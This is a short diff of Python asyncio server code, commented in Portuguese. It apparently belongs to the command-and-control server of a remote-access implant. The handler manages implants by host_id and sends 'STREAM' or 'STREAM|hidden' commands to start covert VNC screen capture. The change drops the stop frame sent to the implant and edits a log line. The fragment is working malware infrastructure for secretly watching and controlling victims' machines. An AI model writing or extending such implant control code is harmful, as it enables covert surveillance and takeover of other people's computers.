@@ -144,11 +144,10 @@ async def handle_implant(reader: asyncio.StreamReader,
                         break  # fio limpo
                 # stop pendente (viewer fechou): 'S' isolado ao implant
                 if vnc.vnc_stop_pending(host_id):
-                    await send_frame_async(writer, b"S")
                     vnc.vnc_clear_stop(host_id)
                     vnc.vnc_deactivate(host_id)
-                    vnc.vnc_stop(host_id)   # viewer foi embora: encerra o ciclo
-                    print(f"[*] VNC: stop ('S') enviado ao host_id={host_id}")
+                    vnc.vnc_stop(host_id)
+                    print(f"[*] VNC: ciclo encerrado host_id={host_id}")
                 else:
                     stream_cmd = b"STREAM|hidden" if vnc.vnc_hidden(host_id) else b"STREAM"
                     await send_frame_async(writer, stream_cmd)
